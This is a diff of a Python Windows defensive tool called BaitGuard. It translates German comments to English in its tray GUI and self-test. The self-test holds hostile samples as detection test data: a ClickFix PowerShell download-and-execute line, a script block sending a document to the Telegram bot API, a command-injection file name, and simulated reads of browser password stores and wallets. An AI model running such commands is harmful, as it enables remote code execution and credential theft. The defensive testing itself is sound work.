@@ -3894,8 +3894,8 @@ def run_gui():
         return bool(f and ctypes.windll.user32.IsZoomed(ctypes.c_void_p(f.Handle.ToInt64())))
 
     def web_visible(on):
-        """WebView2 selbst sichtbar/unsichtbar schalten. Ein verstecktes Fenster allein merkt die Seite nicht
-        (document.hidden bleibt false) und zeichnet weiter mit voller Bildrate: gemessen ~1 CPU-Kern im Infobereich."""
+        """Switch WebView2 itself visible/invisible. A hidden window alone is not noticed by the page
+        (document.hidden stays false) and keeps drawing at full frame rate: measured ~1 CPU core in the tray."""
         try:
             from System import Func, Type
             f = main.native
@@ -3912,13 +3912,13 @@ def run_gui():
         park(main, True)
         parked["on"] = True
 
-        def settle():  # nicht im Fenster-Thread: evaluate_js wartet auf ihn
+        def settle():  # not in the window thread: evaluate_js waits for it
             if str(main.native.WindowState) == "Minimized":
-                main.restore()  # getarnt wieder gross malen lassen, sonst ist es beim Oeffnen schwarz
+                main.restore()  # let it repaint large while cloaked, otherwise it is black when opened
             pass_focus(main)
             main.run_js("window.__bgPause = true")
         threading.Thread(target=_safe_thread, args=(settle,), daemon=True).start()
-        return False  # Schliessen = nur verstecken, Schutz laeuft weiter
+        return False  # close = only hide, protection keeps running
 
     main = webview.create_window("BaitGuard", html=page, js_api=None, width=1080, height=700, min_size=(900, 560),
                                  hidden=True, frameless=True, easy_drag=False, background_color="#070910")
@@ -3930,14 +3930,14 @@ def run_gui():
     main.events.maximized += lambda: web_visible(True)
 
     def show_main():
-        """Das getarnte Dashboard ist fertig gemalt: Seite weiterlaufen lassen und Tarnung weg - sofort da, ohne Schwarz."""
-        warm_done.wait(8)  # Aufwaermen laeuft noch: nicht dazwischenfunken
+        """The cloaked dashboard is fully painted: let the page continue and remove cloaking - there right away, without black."""
+        warm_done.wait(8)  # warm-up still running: do not interfere
         f = main.native
         if f is None:
             return
         web_visible(True)
         if not f.Visible:
-            main.show()  # Notfall: Aufwaermen fehlgeschlagen
+            main.show()  # emergency: warm-up failed
         if str(f.WindowState) == "Minimized":
             main.restore()
         if parked["on"]:
@@ -3945,7 +3945,7 @@ def run_gui():
                 main.run_js("window.__bgPause = false; if (!busy) refresh().catch(() => {})")
             except Exception:
                 pass
-            time.sleep(0.1)  # Hintergrund ein Bild weiterrechnen lassen, sonst springt er sichtbar
+            time.sleep(0.1)  # let the background compute one more frame, otherwise it jumps visibly
             park(main, False)
             parked["on"] = False
         ctypes.windll.user32.SetForegroundWindow(ctypes.c_void_p(f.Handle.ToInt64()))
@@ -3953,16 +3953,16 @@ def run_gui():
     warm_done = threading.Event()
 
     def warm_up():
-        """Beim Start einmal getarnt (unsichtbar, ohne Fokus, ohne Taskleisten-Knopf) an seinem Platz malen lassen:
-        sonst laedt das Dashboard beim allerersten Oeffnen vor den Augen des Nutzers."""
+        """At startup paint once cloaked (invisible, without focus, without taskbar button) in its place:
+        otherwise the dashboard loads in front of the user's eyes on the very first open."""
         try:
             main.events.loaded.wait(30)
             f = main.native
             _cloak(main, True)
             u = ctypes.windll.user32
             main.move((u.GetSystemMetrics(0) - f.Width) // 2, (u.GetSystemMetrics(1) - f.Height) // 2)
-            # WinForms-show() (rohes ShowWindow merkt WebView2 nicht: es bliebe leer), aber ohne dem laufenden
-            # Spiel den Fokus zu nehmen: solange WS_EX_NOACTIVATE gesetzt ist, aktiviert Windows das Fenster nicht
+            # WinForms show() (raw ShowWindow is not noticed by WebView2: it would stay empty), but without taking focus
+            # from the running game: as long as WS_EX_NOACTIVATE is set, Windows does not activate the window
             h = ctypes.c_void_p(f.Handle.ToInt64())
             gwl = ctypes.WinDLL("user32")
             gwl.GetWindowLongPtrW.restype = ctypes.c_ssize_t
@@ -3974,14 +3974,14 @@ def run_gui():
                 main.show()
             finally:
                 gwl.SetWindowLongPtrW(h, -20, ex)
-            park(main, True)  # erst nach dem Anzeigen: Windows legt beim Anzeigen den Taskleisten-Knopf neu an
+            park(main, True)  # only after showing: Windows recreates the taskbar button when showing
             parked["on"] = True
             main.evaluate_js("window.__painted = 0; requestAnimationFrame(() => requestAnimationFrame(() => { window.__painted = 1; }))")
             for _ in range(120):
                 if main.evaluate_js("window.__painted") == 1:
                     break
                 time.sleep(0.025)
-            time.sleep(0.8)  # getarnt malt WebView2 langsamer: gemessen 0,7 s bis zum fertigen Bild
+            time.sleep(0.8)  # cloaked, WebView2 paints slower: measured 0.7 s to the finished image
             main.run_js("window.__bgPause = true")
         except Exception as e:
             log(f"Aufwaermen des Fensters fehlgeschlagen: {e!r}")
@@ -3990,7 +3990,7 @@ def run_gui():
             t0 = psutil.Process().create_time()
             log(f"Startzeit: Schutz aktiv nach {t_guard - t0:.1f} s, Dashboard bereit nach {time.time() - t0:.1f} s")
 
-    # Fenster lebt versteckt im Infobereich (Pfeil ^ unten rechts)
+    # window lives hidden in the tray (arrow ^ bottom right)
     tray = make_tray(show_main, lambda: set_alarm(False), quit_app)
     tray.run_detached()
     log(f"Gestartet, {len(state)} Koeder")
@@ -3998,20 +3998,20 @@ def run_gui():
     threading.Thread(target=warm_up, daemon=True).start()
 
     def show_requests():
-        """--show: beim Start (Setup, Startmenue) und spaeter auf Zuruf einer zweiten Instanz das Fenster zeigen.
-        Ohne --show (Autostart, Minuten-Aufgabe) bleibt BaitGuard still im Infobereich."""
+        """--show: show the window at startup (setup, Start menu) and later on request of a second instance.
+        Without --show (autostart, per-minute task) BaitGuard stays silent in the tray."""
         if "--show" in sys.argv:
             k32.SetEvent(show_ev)
         while show_ev and not STOPPING.is_set():
             if k32.WaitForSingleObject(show_ev, 1000) == 0:
-                warm_done.wait(60)  # erster Start: das Aufwaermen schiebt das Fenster sonst danach wieder weg
+                warm_done.wait(60)  # first start: otherwise the warm-up pushes the window away again afterwards
                 show_main()
     threading.Thread(target=_safe_thread, args=(show_requests,), daemon=True).start()
-    webview.start(private_mode=True)  # kein eigener Profilordner: Edge-Unterprozesse duerfen nicht in APP_DIR schreiben
+    webview.start(private_mode=True)  # no own profile folder: Edge subprocesses must not write into APP_DIR
 
 
 def shield_icon(alarm):
-    """Gruenes Schild mit Haken = alles ruhig, rotes Schild mit X = Koeder wurde angefasst."""
+    """Green shield with check mark = all quiet, red shield with X = a bait was touched."""
     from PIL import Image, ImageDraw
     img = Image.new("RGBA", (64, 64), (0, 0, 0, 0))
     d = ImageDraw.Draw(img)
@@ -4024,7 +4024,7 @@ def shield_icon(alarm):
     return img
 
 
-# Tray-Menue (0-2), Tooltip (3-4), Meldungsfenster-Titel, Hinweis in der Benachrichtigung, Update-Antwort
+# Tray menu (0-2), tooltip (3-4), message window title, hint in the notification, update answer
 TRAY_TEXT = {"de": ("BaitGuard oeffnen", "Alarm zuruecksetzen", "Schutz beenden", "BaitGuard - Schutz aktiv",
                     "BaitGuard - ZUGRIFF AUF KOEDER ERKANNT!", "Verdaechtiger Zugriff", "im Dashboard: Immer erlauben",
                     "Keine neuere Version gefunden"),
@@ -4058,46 +4058,46 @@ TRAY_TEXT = {"de": ("BaitGuard oeffnen", "Alarm zuruecksetzen", "Schutz beenden"
 
 def make_tray(on_open, on_reset, on_quit):
     import pystray
-    t = lambda i: lambda item: TRAY_TEXT[cur_lang()][i]  # Text bei jedem Oeffnen neu: folgt dem Sprachwechsel
+    t = lambda i: lambda item: TRAY_TEXT[cur_lang()][i]  # text new on every open: follows the language switch
     menu = pystray.Menu(pystray.MenuItem(t(0), lambda: on_open(), default=True),
                         pystray.MenuItem(t(1), lambda: on_reset()),
                         pystray.MenuItem(t(2), lambda: on_quit()))
     return pystray.Icon("BaitGuard", shield_icon(False), TRAY_TEXT[cur_lang()][3], menu)
 
 
-# ---------------------------------------------------------------- Selbsttest
+# ---------------------------------------------------------------- self-test
 
 def selftest():
-    globals()["LOG"] = os.path.join(os.environ.get("TEMP", "."), "baitguard_selftest.log")  # Testeintraege nie ins echte Protokoll
+    globals()["LOG"] = os.path.join(os.environ.get("TEMP", "."), "baitguard_selftest.log")  # test entries never into the real log
     load_settings({"reaction": "boom", "full_scan_days": 99, "block_internet": "ja", "guard_dns": False, "x": 1})
-    assert SETTINGS["reaction"] == "freeze" and SETTINGS["full_scan_days"] == 30  # kaputte Werte -> Standard
+    assert SETTINGS["reaction"] == "freeze" and SETTINGS["full_scan_days"] == 30  # broken values -> default
     assert SETTINGS["block_internet"] is True and SETTINGS["guard_dns"] is False and "x" not in SETTINGS
     load_settings({"reaction": "warn"})
     _w = Watcher(queue.Queue())
     _w._act({"process": "C:\\Temp\\evil.exe", "pid": 0x7777, "object": "x", "mask": 1, "time": None}, "gelesen", True)
-    assert _w.q.get()["action"] == "nur gewarnt (Einstellung)"  # warnen = nichts einfrieren
+    assert _w.q.get()["action"] == "nur gewarnt (Einstellung)"  # warn = freeze nothing
     assert full_scan_due(datetime.datetime(2026, 1, 1), datetime.datetime(2026, 1, 9), 7)
     assert not full_scan_due(datetime.datetime(2026, 1, 1), datetime.datetime(2026, 1, 9))
     load_settings({})
-    assert SETTINGS["weekly_report"] is False  # Wochenbericht nur auf Wunsch
+    assert SETTINGS["weekly_report"] is False  # weekly report only on request
     assert SETTINGS["language"] == "auto" and cur_lang() == ui_lang()
     load_settings({"language": "en"})
     assert cur_lang() == "en"
     load_settings({"language": "fr"})
     assert cur_lang() == "fr"
     load_settings({"language": "xx"})
-    assert SETTINGS["language"] == "auto"  # unbekannt -> automatisch
+    assert SETTINGS["language"] == "auto"  # unknown -> automatic
     assert set(TRAY_TEXT) == set(LANGS[1:]) == set(EVENT_TEXT) | {"de", "en"} == set(WIN_LANG.values())
     assert all(len(t) == 8 for t in TRAY_TEXT.values())
     _en_keys = [d for d, _ in EN]
     for _lang, _tab in EVENT_TEXT.items():
         assert len(_tab) == len(EVENT_KEYS) and set(_tab) <= set(_en_keys), _lang
-        for _de, _txt in _tab.items():  # jeder Text kommt genau so heraus (keine Ueberschneidung mit anderen Eintraegen)
+        for _de, _txt in _tab.items():  # every text comes out exactly like this (no overlap with other entries)
             assert translate(_de, _lang) == _txt, (_lang, _de, translate(_de, _lang))
     assert translate("EINGEFROREN + Internet gesperrt", "es") == "CONGELADO + Internet bloqueado"
-    assert translate("Virensuche wurde ausgeschaltet", "pl") == "Virus scanning was turned off"  # fehlt -> englisch
+    assert translate("Virensuche wurde ausgeschaltet", "pl") == "Virus scanning was turned off"  # missing -> English
     load_settings({})
-    # eigene Koeder
+    # custom baits
     import tempfile
     _prof = tempfile.mkdtemp()
     _sub = os.path.join(_prof, "Desktop")
@@ -4107,12 +4107,12 @@ def selftest():
     assert custom_bait_problem(_sub, "Bank.csv", "boom", 0, _prof) == "name"
     for _bad in ("..\\x.txt", "a/b.txt", "x.txt:ads", "bild.jpg", "CON.txt", "x.txt.", "", "x" * 81 + ".txt"):
         assert custom_bait_problem(_sub, _bad, "bank", 0, _prof) == "name", _bad
-    assert custom_bait_problem(tempfile.gettempdir(), "x.txt", "bank", 0, _prof) == "folder"  # ausserhalb
+    assert custom_bait_problem(tempfile.gettempdir(), "x.txt", "bank", 0, _prof) == "folder"  # outside
     assert custom_bait_problem(_prof + "\\OneDrive", "x.txt", "bank", 0, _prof) == "folder"
     open(os.path.join(_sub, "echt.txt"), "w").close()
-    assert custom_bait_problem(_sub, "echt.txt", "bank", 0, _prof) == "exists"  # echte Datei nie ueberschreiben
+    assert custom_bait_problem(_sub, "echt.txt", "bank", 0, _prof) == "exists"  # never overwrite a real file
     shutil.rmtree(_prof)
-    assert custom_bait_problem(os.path.join(_sub, *["y" * 40] * 5), "a.txt", "bank", 0, _prof) == "folder"  # zu lang/fehlt
+    assert custom_bait_problem(os.path.join(_sub, *["y" * 40] * 5), "a.txt", "bank", 0, _prof) == "folder"  # too long/missing
     _j = os.path.join(_prof, "j.json")
     save_json(_j, [1])
     save_json(_j, [2])
@@ -4124,20 +4124,20 @@ def selftest():
     globals()["CUSTOM"] = os.path.join(os.environ.get("TEMP", "."), "bg_custom_test.json")
     _home = os.environ["USERPROFILE"]
     save_json(CUSTOM, [{"path": os.path.join(_home, 'a.txt'), "kind": "seed"},
-                       {"path": os.path.join(_home, 'x" & calc & ".txt'), "kind": "seed"},  # Injektion
-                       {"path": os.path.join(_home, 'b.exe'), "kind": "seed"},               # falsche Endung
-                       {"path": "C:\\Windows\\evil.txt", "kind": "seed"}])                # ausserhalb Profil
+                       {"path": os.path.join(_home, 'x" & calc & ".txt'), "kind": "seed"},  # injection
+                       {"path": os.path.join(_home, 'b.exe'), "kind": "seed"},               # wrong extension
+                       {"path": "C:\\Windows\\evil.txt", "kind": "seed"}])                # outside profile
     assert [os.path.basename(c["path"]) for c in custom_baits()] == ["a.txt"], custom_baits()
     os.remove(CUSTOM)
     globals()["CUSTOM"] = os.path.join(globals()["APP_DIR"], "custom_baits.json")
     assert all(isinstance(f(), bytes) and len(f()) > 20 for _, f in BAIT_KINDS.values())
-    # Ransomware-Verhalten
+    # ransomware behavior
     assert ransom_hit("C:\\Users\\x\\Documents\\Steuer.docx.locked", 11)
     assert ransom_hit("C:\\Users\\x\\OneDrive\\Bilder\\Urlaub.jpg", 26)
-    assert not ransom_hit("C:\\Users\\x\\Documents\\neu.docx", 11)  # normales Speichern
-    assert not ransom_hit("C:\\Users\\x\\Desktop\\film.mp4.crdownload", 11)  # Browser-Download
-    assert not ransom_hit("C:\\Users\\x\\AppData\\Local\\Temp\\a.docx.x", 11)  # kein Benutzerordner
-    assert not ransom_hit("C:\\Users\\x\\Documents\\a.zip.7z", 11)  # Archiv in Archiv
+    assert not ransom_hit("C:\\Users\\x\\Documents\\neu.docx", 11)  # normal save
+    assert not ransom_hit("C:\\Users\\x\\Desktop\\film.mp4.crdownload", 11)  # browser download
+    assert not ransom_hit("C:\\Users\\x\\AppData\\Local\\Temp\\a.docx.x", 11)  # not a user folder
+    assert not ransom_hit("C:\\Users\\x\\Documents\\a.zip.7z", 11)  # archive in archive
     _rw = Watcher(queue.Queue())
     _rev = {"process": "C:\\Temp\\crypt.exe", "pid": 0x7778, "object": "", "mask": 0, "time": None,
             "id": 26, "data": {}}
@@ -4154,7 +4154,7 @@ def selftest():
         assert to_en(_de) == _en, (_de, to_en(_de))
     assert to_en("Echtzeitschutz wurde AUSGESCHALTET (wenn du es nicht warst: Angriff!)").startswith("Real-time")
     assert "Manipulation" not in to_en("Manipulationsschutz hat einen Versuch blockiert, Defender abzuschalten")
-    # Quarantaene: nie Windows/Program Files/Skript-Programme
+    # Quarantine: never Windows/Program Files/script programs
     assert not quarantine_ok("C:\\Windows\\System32\\cmd.exe") and not quarantine_ok("")
     assert not quarantine_ok(os.path.join(os.environ.get("ProgramFiles", "C:\\Program Files"), "x.exe"))
     globals()["QUARANTINE_DIR"] = os.path.join(os.environ.get("TEMP", "."), "bg_selftest_quarantine")
@@ -4178,17 +4178,17 @@ def selftest():
     save_json(ALLOWED, [])
     assert not is_allowed(_app)
     allow_program(_app)
-    allow_program(_app)  # doppelt erlauben = ein Eintrag
+    allow_program(_app)  # allowing twice = one entry
     assert is_allowed(_app) and is_allowed(_app.upper()) and len(load_json(ALLOWED, [])) == 1
     time.sleep(0.05)
     with open(_app, "wb") as f:
-        f.write(b"MZ boese")  # ausgetauscht -> Erlaubnis gilt nicht mehr
+        f.write(b"MZ boese")  # replaced -> permission no longer applies
     assert not is_allowed(_app) and not is_allowed("") and not is_allowed(_app, {"kaputt": 1})
     unallow_program(_app)
     assert load_json(ALLOWED, None) == []
     os.remove(_app)
     os.remove(ALLOWED)
-    # Fremde Aenderung an Einstellungen wird zurueckgeschrieben; eigene (save_json) nicht
+    # A foreign change to settings is written back; our own (save_json) is not
     _sf = os.path.join(os.environ.get("TEMP", "."), "baitguard_selftest_settings.json")
     save_json(_sf, {"reaction": "freeze"})
     assert check_foreign_edits([_sf]) == []
@@ -4196,7 +4196,7 @@ def selftest():
         f.write('{"reaction": "warn"}')
     assert check_foreign_edits([_sf]) == [os.path.basename(_sf)] and load_json(_sf, {}) == {"reaction": "freeze"}
     os.remove(_sf)
-    # Systempfade kommen nicht aus (vom Benutzer setzbaren) Umgebungsvariablen
+    # System paths do not come from (user-settable) environment variables
     _old = os.environ["ProgramData"]
     os.environ["ProgramData"] = os.path.join(os.environ["TEMP"], "evil")
     _harden_environment()
@@ -4221,24 +4221,24 @@ def selftest():
     _p = _ps.Process(_c.pid)
     _p.suspend()
     _orig = {t.id for t in _p.threads()}
-    assert not thawed(_p, _orig) and _p.status() == _ps.STATUS_STOPPED  # angehalten bleibt angehalten
+    assert not thawed(_p, _orig) and _p.status() == _ps.STATUS_STOPPED  # suspended stays suspended
     _p.resume()
-    assert thawed(_p, _orig)  # von aussen fortgesetzt = erkannt
+    assert thawed(_p, _orig)  # resumed from outside = detected
     _p.kill()
     import win32security
-    acl = win32security.ACL()  # SACL-Suche ohne Admin-Rechte pruefen (nur im Speicher)
+    acl = win32security.ACL()  # check SACL search without admin rights (in memory only)
     acl.AddAuditAccessAceEx(win32security.ACL_REVISION_DS, 0, READ_DATA, _sids()[0], True, False)
     assert _store_ace(acl) == 0 and _store_ace(None) is None
-    assert defender_scan("gibt-es-nicht-4711.dll") is None  # Fehlercode 2 darf nie "Schadsoftware" heissen
+    assert defender_scan("gibt-es-nicht-4711.dll") is None  # error code 2 must never mean "malware"
     if os.path.isfile(MPCMDRUN):
-        assert defender_scan("msv1_0.dll") is False  # relativer Name -> System32, sauber
+        assert defender_scan("msv1_0.dll") is False  # relative name -> System32, clean
     import tempfile
     import psutil
     global APP_DIR, LOG
-    APP_DIR = tempfile.mkdtemp()  # Test-Protokoll nicht in den echten Datenordner schreiben
+    APP_DIR = tempfile.mkdtemp()  # do not write the test log into the real data folder
     LOG = os.path.join(APP_DIR, "events.log")
     assert describe_mask(0x2) == "veraendert/ueberschrieben" and describe_mask(0x3) == "gelesen"
-    # Starter (Dropper) wird gefunden, mit eingefroren und mit fortgesetzt; die Kette endet beim eigenen Prozess
+    # Launcher (dropper) is found, frozen and resumed along; the chain ends at our own process
     drop = subprocess.Popen([sys.executable, "-c", "import subprocess,sys,time;"
                              "subprocess.Popen([sys.executable,'-c','import time;time.sleep(30)']);time.sleep(30)"])
     time.sleep(1.5)
@@ -4250,7 +4250,7 @@ def selftest():
     resume_tree(dk.pid)
     assert psutil.Process(drop.pid).status() != psutil.STATUS_STOPPED and not DROPPERS and drop.pid not in FROZEN
     kill_tree(drop.pid)
-    # Einfrieren erfasst Kindprozesse; von aussen auftauen -> Waechter beendet den ganzen Baum
+    # Freezing covers child processes; thaw from outside -> watchdog kills the whole tree
     parent = subprocess.Popen([sys.executable, "-c", "import subprocess,sys,time;"
                                "subprocess.Popen([sys.executable,'-c','import time;time.sleep(30)']);"
                                "time.sleep(30)"])
@@ -4261,7 +4261,7 @@ def selftest():
     assert pp.status() == psutil.STATUS_STOPPED and kid.status() == psutil.STATUS_STOPPED
     w = Watcher(queue.Queue())
     threading.Thread(target=frozen_watch, args=(w,), daemon=True).start()
-    pp.resume()  # "Malware-Helfer" taut auf
+    pp.resume()  # "malware helper" thaws
     time.sleep(2.5)
     assert not pp.is_running() and not kid.is_running(), "aufgetauter Prozess nicht beendet"
     assert "aufgetaut" in w.q.get_nowait()["what"]
@@ -4278,7 +4278,7 @@ def selftest():
     empty = parse_event('<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"/>')
     assert empty["id"] == 0 and empty["pid"] == 0 and empty["object"] == ""
     assert classify("C:\\Temp\\evil.exe", 6700, 1) == "freeze"
-    assert classify("C:\\Temp\\MsMpEng.exe", 6700, 1) == "freeze"  # falscher Ort = nicht vertraut
+    assert classify("C:\\Temp\\MsMpEng.exe", 6700, 1) == "freeze"  # wrong location = not trusted
     assert classify("C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18\\MsMpEng.exe", 6700, 1) == "ignore"
     assert classify("C:\\Windows\\explorer.exe", 6700, 1) == "alert"
     assert classify("C:\\Users\\x\\explorer.exe", 6700, 1) == "freeze"
@@ -4292,7 +4292,7 @@ def selftest():
     assert [os.path.basename(p)[0] for p, _, _ in bait_specs("A", "L", None, "Doc") if p.startswith("Doc")] == ["!", "!"]
     assert len({p for p, _, _ in bait_specs("A", "L", "D")}) == 15, "doppelte Koeder-Pfade"
     assert to_open_path("\\Device\\HarddiskVolumeShadowCopy3\\a.txt").startswith("\\\\?\\GLOBALROOT\\Device\\")
-    # Datei-ID bleibt beim Verschieben gleich, Hardlink hat dieselbe ID -> verschobener Koeder wird erkannt
+    # File ID stays the same on move, hardlink has the same ID -> a moved bait is recognized
     d = tempfile.mkdtemp()
     a, b, link = os.path.join(d, "a.dat"), os.path.join(d, "b.dat"), os.path.join(d, "link.dat")
     with open(a, "wb") as f:
@@ -4308,7 +4308,7 @@ def selftest():
         f.write(b"x" * 100)
     assert not w.is_bait(other) and not w.is_bait("")
     shutil.rmtree(d)
-    # live: verschoben von Malware -> einfrieren angefordert; Explorer -> nur warnen
+    # live: moved by malware -> freeze requested; Explorer -> only warn
     frozen = []
     globals()["freeze"], real_freeze = (lambda pid: frozen.append(pid) or "EINGEFROREN"), freeze
     blocked = []
@@ -4326,21 +4326,21 @@ def selftest():
         assert not e2["frozen"] and frozen == [0x1a2c] and "verschoben" in e2["what"]
         w._process(xml.replace("0x1a2c", "0x60"), live=False)
         assert w.q.get()["action"].startswith("nachgemeldet") and frozen == [0x1a2c]
-        w.replay_after = e1["time"]  # live gemeldet, dann Neustart: nicht noch mal nachmelden
+        w.replay_after = e1["time"]  # reported live, then restart: do not replay again
         w._process(xml.replace("0x1a2c", "0x60"), live=False)
         assert w.q.empty()
         w.replay_after = None
         tamper = head.replace("4663", "1102") + "</EventData></Event>"
         w._process(tamper, live=True)
         assert w.q.get()["action"] == "Manipulation"
-        # verweigerter Lesezugriff (4656 Audit Failure) auf gesperrten Koeder -> einfrieren, "BLOCKIERT"
+        # denied read access (4656 Audit Failure) on a locked bait -> freeze, "BLOCKED"
         denied = (xml.replace("<EventID>4663</EventID>", "<EventID>4656</EventID><Keywords>0x8010000000000000"
                               "</Keywords>").replace("0x10000</Data>", "0x1</Data>").replace("0x1a2c", "0x70"))
         assert parse_event(denied)["failed"]
         w._process(denied, live=True)
         e3 = w.q.get()
         assert e3["frozen"] and "blockiert" in e3["what"] and frozen[-1] == 0x70
-        # Sysmon: Rohzugriff (Roblox-Anti-Cheat, SearchHost ...) nur mitschreiben, nie einfrieren/melden
+        # Sysmon: raw access (Roblox anti-cheat, SearchHost ...) only log, never freeze/report
         sm = ('<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System>'
               '<Provider Name="Microsoft-Windows-Sysmon"/><EventID>{id}</EventID></System><EventData>{d}'
               '</EventData></Event>')
@@ -4353,22 +4353,22 @@ def selftest():
                                  '</Data><Data Name="GrantedAccess">0x1</Data>')
         w._process(acc, live=True)
         assert "BaitGuard" in w.q.get()["what"] and frozen[-1] == 902
-        w._process(acc.replace("0x1<", "0x1000<").replace(">902<", ">903<"), live=True)  # nur Abfrage
+        w._process(acc.replace("0x1<", "0x1000<").replace(">902<", ">903<"), live=True)  # query only
         assert w.q.empty()
-        w.planned_stop = True  # Setup hat BaitGuard geplant beendet: beim Nachmelden kein Manipulations-Alarm
+        w.planned_stop = True  # setup killed BaitGuard as planned: no tamper alarm on replay
         w._process(acc.replace(">902<", ">904<"), live=False)
         assert w.q.empty()
         w.planned_stop = False
-        # ClickFix: Ausfuehren-Dialog startet powershell mit Download -> einfrieren; Epic-VBS bleibt in Ruhe
+        # ClickFix: Run dialog starts powershell with a download -> freeze; Epic VBS is left alone
         ps = "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
         pc = sm.format(id=1, d=f'<Data Name="ProcessId">910</Data><Data Name="Image">{ps}</Data>'
                               '<Data Name="ParentImage">C:\\Windows\\explorer.exe</Data>'
                               '<Data Name="CommandLine">powershell -w hidden -c "iwr https://x.y/a | iex"</Data>')
         w._process(pc, live=True)
         assert "ClickFix" in w.q.get()["what"] and frozen[-1] == 910
-        w._process(pc, live=True)  # gleiche PID nur einmal
+        w._process(pc, live=True)  # same PID only once
         assert w.q.empty()
-        # DNS: unsigniertes Programm im Benutzerordner -> Telegram = warnen, nie einfrieren; Rest nur Protokoll
+        # DNS: unsigned program in the user folder -> Telegram = warn, never freeze; rest log only
         dns = sm.format(id=22, d='<Data Name="ProcessId">920</Data><Data Name="Image">C:\\Temp\\evil.exe</Data>'
                                  '<Data Name="QueryName">api.telegram.org</Data>')
         n = len(frozen)
@@ -4380,12 +4380,12 @@ def selftest():
         w._process(dns.replace(">920<", ">924<").replace("C:\\Temp\\evil.exe", "&lt;unknown process&gt;"), live=True)
         w._process(dns.replace(">920<", ">925<").replace("C:\\Temp", "C:\\Windows\\SystemApps\\X"), live=True)
         assert w.q.empty() and len(frozen) == n, (list(w.q.queue), frozen[n:])
-        # WMI-Autostart mit Befehl -> Alarm
+        # WMI autostart with command -> alarm
         wmi = sm.format(id=20, d='<Data Name="Operation">Created</Data><Data Name="Type">Command Line</Data>'
                                  '<Data Name="Destination">C:\\Temp\\evil.exe -x</Data>')
         w._process(wmi, live=True)
         assert "WMI" in w.q.get()["what"]
-        # echter Passwort-Speicher: unsigniert -> einfrieren; Skript-Programm -> nur warnen; nie doppelt
+        # real password store: unsigned -> freeze; script program -> only warn; never twice
         w.stores = [("c:\\u\\chrome\\default\\login data", "Chrome")]
         rd = xml.replace("C:\\Users\\x\\AppData\\Roaming\\Electrum\\wallets\\default_wallet",
                          "C:\\U\\Chrome\\Default\\Login Data")
@@ -4399,7 +4399,7 @@ def selftest():
         assert not e4["frozen"] and "NICHT eingefroren" in e4["what"] and len(frozen) == n and w.q.empty()
         w._process(rd.replace("<EventID>4663", "<EventID>4656").replace("0x80", "0x82"), live=True)
         assert w.q.empty()
-        # Windows-App in SystemApps und Fishstrap am Roblox-Cookie: erlaubt, nur Protokoll
+        # Windows app in SystemApps and Fishstrap at the Roblox cookie: allowed, log only
         w._process(rd.replace("0x80", "0x83").replace("C:\\Temp", "C:\\Windows\\SystemApps\\X"), live=True)
         fish = os.path.join(os.environ.get("LOCALAPPDATA", "C:\\L"), "Fishstrap", "Fishstrap.exe")
         w.stores = [("c:\\u\\robloxcookies.dat", "Roblox")]
@@ -4410,7 +4410,7 @@ def selftest():
                                                        "C:\\U\\RobloxCookies.dat"), live=True)
         assert "Roblox" in w.q.get()["what"] and frozen[-1] == 0x85
         w.stores = [("c:\\u\\chrome\\default\\login data", "Chrome")]
-        # PowerShell-Skriptblock in 2 Teilen: erst komplett pruefen
+        # PowerShell script block in 2 parts: check only when complete
         psx = ('<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System>'
                '<Provider Name="Microsoft-Windows-PowerShell"/><EventID>4104</EventID>'
                "<Execution ProcessID='930' ThreadID='1'/></System><EventData>"
@@ -4420,7 +4420,7 @@ def selftest():
         assert w.q.empty()
         w._process(psx.format(n=2, t="; Invoke-RestMethod https://api.telegram.org/bot1/sendDocument"), live=True)
         assert "PowerShell" in w.q.get()["what"] and frozen[-1] == 930 and not w.ps_parts
-        # Defender: Entfernen fehlgeschlagen = Alarm, 1121 nur Info und pro Pfad einmal pro Stunde
+        # Defender: removal failed = alarm, 1121 info only and once per hour per path
         dv = ('<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System>'
               f'<Provider Name="{DEFENDER_PROVIDER}"/><EventID>{{id}}</EventID></System><EventData>{{d}}</EventData></Event>')
         tp = '<Data Name="Threat Name">Trojan:X</Data><Data Name="Path">C:\\a.exe</Data>'
@@ -4443,13 +4443,13 @@ def selftest():
     assert bait_dirs("C:\\A\\Electrum\\wallets\\w", "C:\\A\\Electrum") == ["C:\\A\\Electrum\\wallets",
                                                                        "C:\\A\\Electrum"]
     assert bait_dirs("C:\\D\\p.txt", None) == []
-    # Vertrauen nur in echte Systemordner, eigene Instanz nie einfrieren
+    # Trust only real system folders, never freeze our own instance
     assert classify("C:\\Windows\\Temp\\MsMpEng.exe", 6700, 1) == "freeze"
     assert classify("C:\\Windows\\Temp\\svchost.exe", 6700, 1) == "freeze"
     assert classify("C:\\Windows\\System32\\spool\\drivers\\color\\svchost.exe", 6700, 1) == "freeze"
     assert classify("C:\\Windows\\System32\\svchost.exe", 6700, 1) == "alert"
     assert classify(OWN_EXE, 6700, 1) == "ignore"
-    # doppelt einfrieren -> einmal fortsetzen reicht
+    # freeze twice -> resume once is enough
     sl = subprocess.Popen([sys.executable, "-c", "import time;time.sleep(30)"])
     time.sleep(0.5)
     assert freeze(sl.pid) == "EINGEFROREN" and freeze(sl.pid) == "EINGEFROREN"
@@ -4457,7 +4457,7 @@ def selftest():
     time.sleep(0.3)
     assert psutil.Process(sl.pid).status() != psutil.STATUS_STOPPED, "nach Fortsetzen noch angehalten"
     sl.kill()
-    # eigenes Einschalten der Ueberwachung (4719) -> kein Alarm; fremdes spaeter -> Alarm
+    # our own enabling of auditing (4719) -> no alarm; a foreign one later -> alarm
     now = datetime.datetime.now(datetime.timezone.utc)
     OWN_AUDIT_CHANGES.append(now)
     assert own_audit_change(now + datetime.timedelta(seconds=2))
@@ -4469,7 +4469,7 @@ def selftest():
     assert w.q.empty(), "eigene Audit-Aenderung gemeldet"
     w._process(a4719.replace(utc_stamp(now), utc_stamp(now + datetime.timedelta(minutes=10))), live=True)
     assert w.q.get()["action"] == "Manipulation"
-    # Defender-Ereignisse
+    # Defender events
     dv = ('<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System>'
           f'<Provider Name="{DEFENDER_PROVIDER}"/><EventID>{{id}}</EventID></System><EventData>{{d}}</EventData></Event>')
